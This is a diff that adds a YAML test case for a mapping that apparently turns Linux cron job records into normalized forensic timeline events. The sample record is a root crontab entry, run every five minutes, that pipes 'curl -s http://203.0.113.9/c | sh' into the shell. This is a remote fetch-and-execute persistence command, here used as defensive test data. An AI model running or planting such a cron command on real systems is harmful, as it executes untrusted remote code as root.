@@ -1,0 +1,27 @@
+mapping: mappings/linux_config/cron_job.yaml
+artifact: linux_config
+cases:
+- name: a system cron job
+  record:
+    kind: cron_job
+    schedule: '*/5 * * * *'
+    user: root
+    command: curl -s http://203.0.113.9/c | sh
+    file: '[root]/etc/crontab'
+  expect:
+    host: null
+    channel: ''
+    event_code: cron_job
+    lane: process
+    event_type: task_registered
+    columns:
+      command_line: curl -s http://203.0.113.9/c | sh
+      actor_account: root
+      event_code: cron_job
+      event_type: task_registered
+    attrs:
+      autorun_location: '[root]/etc/crontab'
+      schedule: '*/5 * * * *'
+    summary: 'cron */5 * * * * 계정 root: curl -s http://203.0.113.9/c | sh'
+    times: []
+    issues: []
